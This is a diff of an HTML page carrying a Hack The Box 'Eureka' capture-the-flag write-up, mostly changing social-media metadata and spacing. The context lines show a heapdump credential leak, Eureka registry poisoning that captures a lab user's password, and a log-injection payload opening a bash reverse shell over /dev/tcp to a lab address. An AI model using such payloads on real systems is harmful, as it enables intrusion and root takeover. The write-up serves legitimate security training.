@@ -4,8 +4,20 @@
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width,initial-scale=1" />
   <title>Eureka: Hack The Box Hard Linux Write-up | SVFEAR</title>
-  <meta name="description" content="Hack The Box Eureka (Hard, Linux): full foothold-to-root write-up as a clean command log. Solved 4 May 2025, machine rank #631, 1105 XP. No flags published."/>
-  <link rel="canonical" href="https://svfear.github.io/cyberseeker/eureka-htb-writeup.html"/>
+<meta name="description" content="HTB Eureka (Hard, Linux): foothold to root as a clean command log, with the reasoning kept next to each step. No flags published.">
+<link rel="canonical" href="https://svfear.github.io/cyberseeker/eureka-htb-writeup.html">
+<meta property="og:site_name" content="Ahmed Mahmoud (svfear)">
+<meta property="og:title" content="Eureka: Hack The Box Hard Linux Write-up">
+<meta property="og:description" content="HTB Eureka (Hard, Linux): foothold to root as a clean command log, with the reasoning kept next to each step. No flags published.">
+<meta property="og:image" content="https://svfear.github.io/cyberseeker/og-card.png?v=39914ea487">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:url" content="https://svfear.github.io/cyberseeker/eureka-htb-writeup.html">
+<meta property="og:type" content="article">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="Eureka: Hack The Box Hard Linux Write-up">
+<meta name="twitter:description" content="HTB Eureka (Hard, Linux): foothold to root as a clean command log, with the reasoning kept next to each step. No flags published.">
+<meta name="twitter:image" content="https://svfear.github.io/cyberseeker/og-card.png?v=39914ea487">
   <meta name="theme-color" content="#0a0a0a"/>
   <meta property="article:published_time" content="2025-05-04"/>
   <meta property="article:author" content="Ahmed Mahmoud"/>
@@ -118,7 +130,6 @@ pre{max-width:100%}
 @media(max-width:520px){.hero-in{flex-direction:column;align-items:flex-start}.ach-card{flex:1 1 100%;display:block;max-width:560px}.ach-card img{width:100%;height:auto;margin:0;border:1px solid #2a2a2a;border-radius:6px;box-shadow:none;display:block}
 .ach-badge{width:112px;height:112px}}
 </style>
-
 <!-- ===== SVFEAR REBRAND PREVIEW LAYER ===== -->
 <style id="svfear-brand">
 .nav-logo,.site-bar-logo,.foot-brand{display:inline-flex;align-items:center;gap:.6rem;letter-spacing:.16em;font-weight:700}
@@ -142,17 +153,6 @@ pre{max-width:100%}
 <link rel="stylesheet" href="fonts.css">
 <link rel="stylesheet" href="article.css">
 <link rel="stylesheet" href="v2.css">
-<meta property="og:title" content="Eureka: Hack The Box Hard Linux Write-up | SVFEAR">
-<meta property="og:description" content="Hack The Box Eureka (Hard, Linux): full foothold-to-root write-up as a clean command log. Solved 4 May 2025, machine rank #631, 1105 XP. No flags published. Last updated 22 Dec 2026.">
-<meta property="og:image" content="https://svfear.github.io/cyberseeker/og-image.jpg?v=a6da8c3fe6">
-<meta property="og:image:width" content="1200">
-<meta property="og:image:height" content="630">
-<meta property="og:url" content="https://svfear.github.io/cyberseeker/eureka-htb-writeup.html">
-<meta property="og:type" content="website">
-<meta name="twitter:card" content="summary_large_image">
-<meta name="twitter:title" content="Eureka: Hack The Box Hard Linux Write-up | SVFEAR">
-<meta name="twitter:description" content="Hack The Box Eureka (Hard, Linux): full foothold-to-root write-up as a clean command log. Solved 4 May 2025, machine rank #631, 1105 XP. No flags published. Last updated 22 Dec 2026.">
-<meta name="twitter:image" content="https://svfear.github.io/cyberseeker/og-image.jpg?v=a6da8c3fe6">
 <link rel="stylesheet" href="nav.css">
 </head>
 <body>
@@ -205,7 +205,6 @@ pre{max-width:100%}
     <a target="_blank" rel="noopener noreferrer" class="bar-cv" href="resume.pdf">CV</a>
   </div>
 </header>
-
 <div class="pbar"></div>
 <main class="wrap">
   <div class="art-top">
@@ -221,7 +220,6 @@ pre{max-width:100%}
       <div><dt>Evidence</dt><dd>Command log<small>Attack path</small></dd></div>
     </dl>
   </div>
-
   <div class="art-layout">
     <aside class="toc" id="toc" aria-label="Contents"></aside>
     <article class="art-body">
@@ -240,7 +238,6 @@ pre{max-width:100%}
     <p><strong>Target:</strong> <code>furni.htb</code> / <code>eureka.htb</code>
 <strong>Attack Path:</strong> Spring Boot Actuator Leak → Heapdump Extraction → SSH Foothold → Eureka Service Registry Poisoning → Cron Log Injection → Root.</p>
 <hr />
-
     <section id="s1-1-initial-recon-amp-the-foothold" class="card">
 <h2>1. Initial Recon &amp; The Foothold</h2>
 <p>The initial Nmap scan revealed SSH (22) and HTTP (80) open, with the web server redirecting to <code>furni.htb</code>. The box has a secondary port, <code>8761</code>, running a Tomcat instance.</p>
@@ -256,7 +253,6 @@ I downloaded the 76MB heapdump and parsed it using <strong>JDumpSpider</strong>.
 <p>Using these credentials, I authenticated via SSH:</p>
 <pre><code class="language-bash">ssh oscar190@furni.htb
 </code></pre>
-
 </section>
 <section id="s2-2-lateral-movement-eureka-service-hijack" class="card">
 <h2>2. Lateral Movement: Eureka Service Hijack</h2>
@@ -295,7 +291,6 @@ server:
 <p>Shortly after, my listener caught an incoming HTTP POST request containing the login attempt of another user:
 <code>username=miranda.wise%40furni.htb&amp;password=IL%21veT0Be%26BeT0L----</code></p>
 <p>URL-decoding the password revealed: <code>IL!veT0Be&amp;BeT0L----</code>. I then SSH'd in as <code>miranda-wise</code> to grab the user flag.</p>
-
 </section>
 <section id="s3-3-privilege-escalation-cron-log-injectio" class="card">
 <h2>3. Privilege Escalation: Cron Log Injection</h2>
@@ -309,7 +304,6 @@ echo 'HTTP Status: x [$(/bin/bash -i &gt;&amp; /dev/tcp/10.10.14.x/1337 0&gt;&am
 </code></pre>
 <p>When the root cron job executed <code>/opt/log_analyse.sh</code>, the script evaluated my payload, resulting in a reverse shell as <code>root</code>. </p>
 <hr />
-
 </section>
     <section id="achievement" class="card">
       <h2>Achievement</h2>
@@ -322,7 +316,6 @@ echo 'HTTP Status: x [$(/bin/bash -i &gt;&amp; /dev/tcp/10.10.14.x/1337 0&gt;&am
         </div>
       </div>
     </section>
-
     <section id="references" class="card">
       <h2>References</h2>
       <ul>
@@ -332,14 +325,12 @@ echo 'HTTP Status: x [$(/bin/bash -i &gt;&amp; /dev/tcp/10.10.14.x/1337 0&gt;&am
     </section>
     </article>
   </div>
-
   <div class="art-end">
     <a class="btn" href="cat-htb-writeup.html">&larr; Cat</a>
     <a class="btn pri" href="htb-footprinting-lab-hard.html">Footprinting Lab, Hard &rarr;</a>
     <span class="sp"></span>
     <a class="btn" href="index.html#contact">Contact</a>
   </div>
-
   <footer class="foot">
       <p class="stamp">Last updated <time datetime="2026-12-22">22 Dec 2026</time></p>
     <span>&copy; 2026 Ahmed Mahmoud</span>
@@ -348,7 +339,6 @@ echo 'HTTP Status: x [$(/bin/bash -i &gt;&amp; /dev/tcp/10.10.14.x/1337 0&gt;&am
     <span class="sp"><button class="kbtn" type="button" data-cmdk><kbd>&#8984;K</kbd> search</button></span>
   </footer>
 </main>
-
 <button class="up" type="button" aria-label="Back to top">&#8593;</button>
 <script src="v2.js" defer></script>
 </body>
